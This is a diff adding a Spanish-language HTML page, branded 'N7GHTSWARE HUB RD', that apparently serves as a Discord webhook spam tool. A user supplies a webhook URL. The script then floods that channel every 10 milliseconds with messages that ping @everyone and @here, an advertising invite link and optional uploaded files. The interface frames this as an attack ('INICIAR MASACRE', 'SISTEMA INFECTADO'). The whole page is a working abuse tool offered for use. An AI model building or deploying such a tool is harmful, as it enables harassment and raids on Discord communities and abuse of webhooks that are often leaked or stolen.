@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>N7GHTSWARE HUB RD ☠️🤫</title>
+    <link href="https://fonts.googleapis.com/css2?family=Press+Start+2P&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --blood: #ff0000;
+            --dark-blood: #660000;
+            --bg: #000000;
+            --hacker: #00ff00;
+        }
+
+        body { 
+            background-color: var(--bg); 
+            color: white; 
+            font-family: 'Press Start 2P', cursive;
+            display: flex; justify-content: center; align-items: center;
+            min-height: 100vh; margin: 0; padding: 15px;
+            background-image: radial-gradient(circle, #2a0000 0%, #000000 100%);
+        }
+
+        .container { 
+            width: 100%; max-width: 450px; 
+            background: rgba(0, 0, 0, 0.98);
+            padding: 25px; border-radius: 30px; 
+            border: 4px double var(--dark-blood);
+            box-shadow: 0 0 50px var(--dark-blood);
+            text-align: center;
+        }
+
+        h2 { 
+            color: var(--blood); font-size: 13px; margin-bottom: 20px;
+            text-shadow: 0 0 15px var(--blood);
+            animation: glitch 0.2s infinite;
+        }
+
+        @keyframes glitch {
+            0% { transform: skew(3deg); }
+            50% { transform: skew(-3deg); color: #fff; text-shadow: 2px 0 blue; }
+            100% { transform: skew(0); }
+        }
+
+        .stats { color: var(--hacker); font-size: 8px; margin-bottom: 15px; display: block; }
+
+        input, textarea { 
+            width: 100%; padding: 12px; margin: 8px 0; border-radius: 10px; 
+            border: 2px solid #333; background: #050505; color: var(--hacker); 
+            box-sizing: border-box; outline: none; font-family: 'Press Start 2P'; font-size: 8px;
+        }
+
+        .label-text { font-size: 7px; color: var(--blood); text-align: left; display: block; margin-top: 5px; }
+
+        .btn-group { display: flex; flex-direction: column; gap: 10px; margin: 15px 0; }
+
+        button { 
+            width: 100%; padding: 15px; border: none; border-radius: 12px; 
+            cursor: pointer; font-size: 8px; color: #fff; font-family: 'Press Start 2P';
+            box-shadow: 0 4px #000; transition: 0.1s;
+        }
+
+        button:active { transform: translateY(2px); box-shadow: 0 2px #000; }
+
+        .btn-check { background: #1a1a1a; border: 1px solid var(--hacker); color: var(--hacker); }
+        .btn-spam { background: linear-gradient(to bottom, #ff0000, #440000); font-weight: bold; }
+        .btn-stop { background: #333; color: #bbb; }
+        .btn-clear { background: #444; color: #ff0000; border: 1px solid #ff0000; }
+        .btn-single { background: #004400; border: 1px solid var(--hacker); color: var(--hacker); margin-top: 10px;}
+
+        /* ESTILO PARA SUBIR ARCHIVOS */
+        .file-box {
+            position: relative; width: 100%; height: 50px; margin: 10px 0;
+            border: 2px dashed var(--blood); border-radius: 15px;
+            display: flex; align-items: center; justify-content: center;
+            background: rgba(255, 0, 0, 0.05);
+        }
+
+        .file-box input { position: absolute; width: 100%; height: 100%; opacity: 0; cursor: pointer; }
+        .file-label { font-size: 7px; text-align: center; color: var(--blood); }
+
+        .btn-discord { 
+            background: #5865F2; margin-top: 15px; text-decoration: none; 
+            display: block; color: white; padding: 15px; border-radius: 15px; font-size: 8px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>N7GHTSWARE HUB RD ☠️🤫</h2>
+    <span class="stats" id="counter">SISTEMA INFECTADO: 0 MSG</span>
+
+    <input type="text" id="webhookUrl" placeholder="WEBHOOK URL...">
+    <input type="text" id="webhookName" placeholder="NOMBRE DEL BOT..." value="N7GHTSWARE HUB RD ☠️">
+    
+    <span class="label-text">LINK DE TU SERVIDOR:</span>
+    <input type="text" id="serverLink" value="https://discord.gg/uAr9c8snt">
+
+    <div class="btn-group">
+        <button class="btn-check" onclick="checkWebhook()">PROBAR CONEXIÓN</button>
+        <button class="btn-spam" id="spamBtn" onclick="startSpam()">INICIAR MASACRE 🔥</button>
+        <button class="btn-stop" onclick="stopSpam()">DETENER TODO</button>
+        <button class="btn-clear" onclick="clearFields()">LIMPIAR MENSAJES 🧹</button>
+    </div>
+
+    <span class="label-text">TU MENSAJE:</span>
+    <textarea id="message" rows="3">N7GHTSWARE HUB ON TOP ☠️🔥</textarea>
+    
+    <div class="file-box">
+        <span class="file-label" id="fileTxt">📁 SUBIR FOTO/VIDEO/ARCHIVO</span>
+        <input type="file" id="fileInput" onchange="document.getElementById('fileTxt').innerText='ARCHIVO LISTO ✅'">
+    </div>
+
+    <button class="btn-single" onclick="sendMessage()">ENVIAR UN MENSAJE 🗡️</button>
+
+    <a href="https://discord.gg/uAr9c8snt" target="_blank" class="btn-discord">UNIRSE AL DISCORD 🔗</a>
+</div>
+
+<script>
+    let spamInterval = null;
+    let count = 0;
+
+    const DEFAULT_TEXT = "N7GHTSWARE HUB ON TOP ☠️🔥";
+    const DEFAULT_LINK = "https://discord.gg/uAr9c8snt";
+
+    async function checkWebhook() {
+        const url = document.getElementById('webhookUrl').value;
+        if(!url) return alert("¡Falta la URL!");
+        try {
+            const res = await fetch(url);
+            alert(res.ok ? "ONLINE ✅" : "OFFLINE 💀");
+        } catch (e) { alert("ERROR ❌"); }
+    }
+
+    function clearFields() {
+        document.getElementById('message').value = DEFAULT_TEXT;
+        document.getElementById('serverLink').value = DEFAULT_LINK;
+        document.getElementById('fileInput').value = ""; // Limpia el archivo
+        document.getElementById('fileTxt').innerText = "📁 SUBIR FOTO/VIDEO/ARCHIVO";
+        count = 0;
+        document.getElementById('counter').innerText = "SISTEMA INFECTADO: 0 MSG";
+    }
+
+    async function sendMessage() {
+        const url = document.getElementById('webhookUrl').value;
+        const msg = document.getElementById('message').value;
+        const name = document.getElementById('webhookName').value;
+        const link = document.getElementById('serverLink').value;
+        const fileInput = document.getElementById('fileInput');
+
+        if(!url) return;
+
+        const mentions = "||@everyone @here||";
+        
+        let payload = {
+            username: name,
+            content: `${mentions}\n${msg}\n\n📢 **Servidor:** ${link}\n☠️ N7GHTSWARE HUB RD ☠️`
+        };
+
+        try {
+            // LÓGICA PARA ENVIAR CON ARCHIVO
+            if (fileInput.files.length > 0) {
+                const formData = new FormData();
+                formData.append('payload_json', JSON.stringify(payload));
+                formData.append('file', fileInput.files[0]);
+                fetch(url, { method: 'POST', body: formData });
+            } else {
+                fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            }
+            count++;
+            document.getElementById('counter').innerText = "SISTEMA INFECTADO: " + count + " MSG";
+        } catch (e) {}
+    }
+
+    function startSpam() {
+        const url = document.getElementById('webhookUrl').value;
+        if (!url) return alert("¡Pon la Webhook!");
+        
+        if (!spamInterval) {
+            document.getElementById('spamBtn').innerText = "ATACANDO... 🔪";
+            spamInterval = setInterval(sendMessage, 10);
+        }
+    }
+
+    function stopSpam() {
+        if(spamInterval) {
+            clearInterval(spamInterval);
+            spamInterval = null;
+            document.getElementById('spamBtn').innerText = "INICIAR MASACRE";
+        }
+    }
+</script>
+</body>
+</html>
